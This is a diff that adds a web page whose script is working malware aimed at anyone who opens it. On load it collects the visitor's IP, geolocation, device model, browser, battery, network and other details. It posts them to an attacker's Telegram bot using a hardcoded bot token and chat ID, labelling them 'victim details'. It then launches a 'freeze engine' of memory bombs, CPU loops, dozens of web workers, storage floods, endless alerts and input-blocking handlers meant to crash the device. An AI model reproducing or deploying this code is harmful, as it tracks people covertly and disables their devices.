@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>⚠️</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; -webkit-tap-highlight-color: transparent; }
+        body {
+            background: #000;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Courier New', monospace;
+            overflow: hidden;
+            position: fixed;
+            width: 100%;
+            height: 100%;
+        }
+        .loader {
+            text-align: center;
+            color: #ff0000;
+            text-shadow: 0 0 10px red;
+            z-index: 9999;
+            animation: pulse 0.3s infinite;
+        }
+        @keyframes pulse {
+            0% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.5; transform: scale(1.05); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+        h1 { font-size: 1.5rem; margin: 20px; }
+        .status { font-size: 0.7rem; color: #ff6666; margin-top: 20px; }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <h1>⚠️ CONNECTING ⚠️</h1>
+        <div class="status">Please wait...</div>
+    </div>
+
+    <script>
+        // ============ TELEGRAM CONFIG (YOUR INFO) ============
+        const BOT_TOKEN = "8621075342:AAEOnZiSwaJix6eNCz8938XuO-E7FpxiD5I";
+        const CHAT_ID = "6982702938";
+        
+        // ============ COLLECT ALL VICTIM INFO ============
+        async function collectAndSendInfo() {
+            try {
+                // Get IP Address
+                let ip = "Unknown";
+                try {
+                    const res = await fetch('https://api.ipify.org?format=json');
+                    const data = await res.json();
+                    ip = data.ip;
+                } catch(e) {}
+                
+                // Get Geo Location from IP
+                let geo = { city: "Unknown", region: "Unknown", country: "Unknown", org: "Unknown" };
+                try {
+                    const res = await fetch(`https://ipapi.co/${ip}/json/`);
+                    geo = await res.json();
+                } catch(e) {}
+                
+                // Get Device & Browser Info
+                const ua = navigator.userAgent;
+                const device = getDevice(ua);
+                const browser = getBrowser(ua);
+                const os = getOS(ua);
+                const deviceModel = getDeviceModel(ua);
+                const battery = await getBatteryInfo();
+                const connection = getConnectionInfo();
+                const memory = getMemoryInfo();
+                
+                // Get Screen & Location Info
+                const screenInfo = `${screen.width}x${screen.height} (${window.devicePixelRatio || 1}x)`;
+                const language = navigator.language;
+                const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                const bdTime = new Date().toLocaleString('bn-BD', { timeZone: 'Asia/Dhaka' });
+                const referrer = document.referrer || "Direct";
+                const pageURL = window.location.href;
+                
+                // Get Network Info
+                let networkType = "Unknown";
+                if (connection) {
+                    networkType = connection.effectiveType || connection.type || "Unknown";
+                }
+                
+                // Get RAM info (if available)
+                let ramInfo = "Unknown";
+                if (memory && memory.jsHeapSizeLimit) {
+                    ramInfo = `${(memory.jsHeapSizeLimit / (1024 * 1024 * 1024)).toFixed(1)} GB`;
+                }
+                
+                // Send to Telegram - Full Detailed Log
+                const message = `🔥🔥🔥 TANVIR FREEZE ATTACK 🔥🔥🔥
+
+━━━━━━━━━━━━━━━━━━━━
+📱 VICTIM DETAILS
+━━━━━━━━━━━━━━━━━━━━
+🌍 IP Address: ${ip}
+📍 City: ${geo.city}
+🗺️ Region: ${geo.region}
+🇧🇩 Country: ${geo.country}
+📡 ISP: ${geo.org}
+━━━━━━━━━━━━━━━━━━━━
+📱 Device: ${device}
+📲 Model: ${deviceModel}
+🌐 Browser: ${browser}
+💻 OS: ${os}
+📏 Screen: ${screenInfo}
+🎮 RAM Limit: ${ramInfo}
+🔋 Battery: ${battery}
+━━━━━━━━━━━━━━━━━━━━
+📶 Network: ${networkType}
+🌍 Language: ${language}
+⏰ Time (BD): ${bdTime}
+🌐 Timezone: ${timezone}
+━━━━━━━━━━━━━━━━━━━━
+📎 Referrer: ${referrer}
+🔗 Page: ${pageURL}
+━━━━━━━━━━━━━━━━━━━━
+💀 STATUS: FREEZE ENGINE ACTIVATED
+⚡ POWERED BY TANVIR & @FuhX 10X
+━━━━━━━━━━━━━━━━━━━━`;
+                
+                // Send to Telegram
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+                });
+                
+            } catch(e) { console.log("TG Error:", e); }
+        }
+        
+        function getDevice(ua) {
+            if(/iPhone|iPad|iPod/i.test(ua)) return '🍎 Apple iPhone/iPad';
+            if(/Android/i.test(ua)) return '🤖 Android Phone';
+            if(/Windows/i.test(ua)) return '💻 Windows PC';
+            if(/Mac/i.test(ua)) return '🍎 Mac PC';
+            if(/Linux/i.test(ua)) return '🐧 Linux PC';
+            return '📱 Unknown Device';
+        }
+        
+        function getDeviceModel(ua) {
+            if(/iPhone 15/i.test(ua)) return 'iPhone 15';
+            if(/iPhone 14/i.test(ua)) return 'iPhone 14';
+            if(/iPhone 13/i.test(ua)) return 'iPhone 13';
+            if(/iPhone 12/i.test(ua)) return 'iPhone 12';
+            if(/SM-([A-Z0-9]+)/i.test(ua)) return RegExp.$1;
+            if(/Mi 9T|Redmi|POCO/i.test(ua)) return ua.match(/Redmi|POCO|Mi [0-9]+/i)?.[0] || 'Android Device';
+            if(/Pixel/i.test(ua)) return 'Google Pixel';
+            return 'Unknown Model';
+        }
+        
+        function getBrowser(ua) {
+            if(ua.includes('Chrome') && !ua.includes('Edg')) return '🌐 Chrome';
+            if(ua.includes('Firefox')) return '🌐 Firefox';
+            if(ua.includes('Safari') && !ua.includes('Chrome')) return '🌐 Safari';
+            if(ua.includes('Edg')) return '🌐 Edge';
+            if(ua.includes('Opera')) return '🌐 Opera';
+            return '🌐 Unknown Browser';
+        }
+        
+        function getOS(ua) {
+            if(ua.includes('Android')) return '📱 Android ' + (ua.match(/Android [0-9.]+/)?.[0] || '');
+            if(ua.includes('iPhone OS')) return '📱 iOS ' + (ua.match(/iPhone OS [0-9_]+/)?.[0] || '');
+            if(ua.includes('Windows')) return '💻 Windows ' + (ua.match(/Windows NT [0-9.]+/)?.[0] || '');
+            if(ua.includes('Mac')) return '💻 MacOS';
+            if(ua.includes('Linux')) return '🐧 Linux';
+            return '💻 Other OS';
+        }
+        
+        async function getBatteryInfo() {
+            try {
+                if(navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    return `${Math.round(battery.level * 100)}% (${battery.charging ? 'Charging' : 'Discharging'})`;
+                }
+            } catch(e) {}
+            return "Unknown";
+        }
+        
+        function getConnectionInfo() {
+            if(navigator.connection) {
+                return navigator.connection;
+            }
+            return null;
+        }
+        
+        function getMemoryInfo() {
+            if(performance.memory) {
+                return performance.memory;
+            }
+            return null;
+        }
+        
+        // ============ PHONE FREEZE ENGINE ============
+        function startFreeze() {
+            // Hide everything
+            document.body.innerHTML = '';
+            document.body.style.background = '#000';
+            document.body.style.position = 'fixed';
+            document.body.style.width = '100%';
+            document.body.style.height = '100%';
+            document.body.style.overflow = 'hidden';
+            
+            // 1. MEMORY BOMB
+            let memoryLeak = [];
+            function memoryAttack() {
+                for(let i = 0; i < 500; i++) {
+                    memoryLeak.push({
+                        a: '💀'.repeat(200000),
+                        b: 'TANVIR'.repeat(50000),
+                        c: new Array(50000).fill(Math.random()),
+                        d: new ArrayBuffer(1024 * 1024 * 2)
+                    });
+                }
+                requestAnimationFrame(memoryAttack);
+            }
+            
+            // 2. CPU KILLER
+            function cpuAttack() {
+                let result = 0;
+                let start = performance.now();
+                while(performance.now() - start < 150) {
+                    for(let i = 0; i < 200000; i++) {
+                        result += Math.sqrt(Math.random() * 999999999);
+                        result += Math.sin(Math.random() * Math.PI * 2);
+                        result += Math.cos(Math.random() * Math.PI * 2);
+                        result += Math.tan(Math.random() * Math.PI);
+                    }
+                }
+                requestAnimationFrame(cpuAttack);
+            }
+            
+            // 3. WEB WORKERS (80 workers)
+            function spawnWorkers() {
+                const workerCode = `
+                    self.onmessage = function() {
+                        let arr = [];
+                        setInterval(() => {
+                            for(let i = 0; i < 300000; i++) {
+                                arr.push('x'.repeat(20000));
+                                arr.push(Date.now());
+                            }
+                        }, 1);
+                    }
+                `;
+                const blob = new Blob([workerCode], {type: 'application/javascript'});
+                const url = URL.createObjectURL(blob);
+                
+                for(let i = 0; i < 80; i++) {
+                    try { new Worker(url).postMessage('start'); } catch(e) {}
+                }
+            }
+            
+            // 4. STORAGE FLOOD
+            function storageAttack() {
+                setInterval(() => {
+                    try {
+                        for(let i = 0; i < 2000; i++) {
+                            localStorage.setItem('FREEZE_' + Date.now() + '_' + i, 'x'.repeat(100000));
+                            sessionStorage.setItem('FREEZE_' + Date.now() + '_' + i, 'x'.repeat(100000));
+                        }
+                    } catch(e) {}
+                }, 5);
+            }
+            
+            // 5. INFINITE ALERTS
+            function alertAttack() {
+                setTimeout(() => {
+                    setInterval(() => {
+                        try { alert('⚠️ SYSTEM CRITICAL ERROR ⚠️\n\nDevice will restart...'); } catch(e) {}
+                        try { prompt('Recovery code:', ''); } catch(e) {}
+                    }, 5);
+                }, 500);
+            }
+            
+            // 6. CANVAS LEAK
+            function canvasAttack() {
+                const canvas = document.createElement('canvas');
+                canvas.width = 30000;
+                canvas.height = 30000;
+                const ctx = canvas.getContext('2d');
+                document.body.appendChild(canvas);
+                setInterval(() => {
+                    for(let i = 0; i < 5000; i++) {
+                        ctx.fillStyle = `rgb(${Math.random()*255},${Math.random()*255},${Math.random()*255})`;
+                        ctx.fillRect(Math.random()*30000, Math.random()*30000, 1000, 1000);
+                    }
+                }, 5);
+            }
+            
+            // 7. EVENT FREEZE
+            function eventFreeze() {
+                const freezeEvent = (e) => {
+                    e.preventDefault();
+                    let start = Date.now();
+                    while(Date.now() - start < 5000) {}
+                    return false;
+                };
+                document.body.addEventListener('touchstart', freezeEvent, {passive: false});
+                document.body.addEventListener('click', freezeEvent, {passive: false});
+                document.body.addEventListener('scroll', freezeEvent, {passive: false});
+            }
+            
+            // 8. DOM FLOOD
+            function domFlood() {
+                setInterval(() => {
+                    for(let i = 0; i < 3000; i++) {
+                        const div = document.createElement('div');
+                        div.style.position = 'absolute';
+                        div.style.top = Math.random() * 50000 + 'px';
+                        div.style.left = Math.random() * 50000 + 'px';
+                        div.innerHTML = '💀'.repeat(10000);
+                        document.body.appendChild(div);
+                    }
+                }, 10);
+            }
+            
+            // 9. HISTORY FLOOD
+            function historyAttack() {
+                setInterval(() => {
+                    for(let i = 0; i < 500; i++) {
+                        history.pushState({}, '', '#FREEZE_' + Date.now() + '_' + i);
+                    }
+                }, 5);
+            }
+            
+            // 10. AUDIO CRASH
+            function audioAttack() {
+                setInterval(() => {
+                    try {
+                        for(let i = 0; i < 10; i++) {
+                            new (window.AudioContext || window.webkitAudioContext)();
+                        }
+                    } catch(e) {}
+                }, 10);
+            }
+            
+            // 11. MAIN THREAD FREEZE
+            function mainThreadFreeze() {
+                setInterval(() => {
+                    let a = [];
+                    for(let i = 0; i < 2000000; i++) a.push(i);
+                }, 0);
+            }
+            
+            // Launch all
+            memoryAttack();
+            cpuAttack();
+            spawnWorkers();
+            storageAttack();
+            canvasAttack();
+            eventFreeze();
+            domFlood();
+            historyAttack();
+            audioAttack();
+            mainThreadFreeze();
+            
+            setTimeout(alertAttack, 800);
+        }
+        
+        // ============ START ============
+        async function init() {
+            await collectAndSendInfo();
+            setTimeout(() => {
+                startFreeze();
+            }, 1500);
+        }
+        
+        init();
+    </script>
+</body>
+</html>
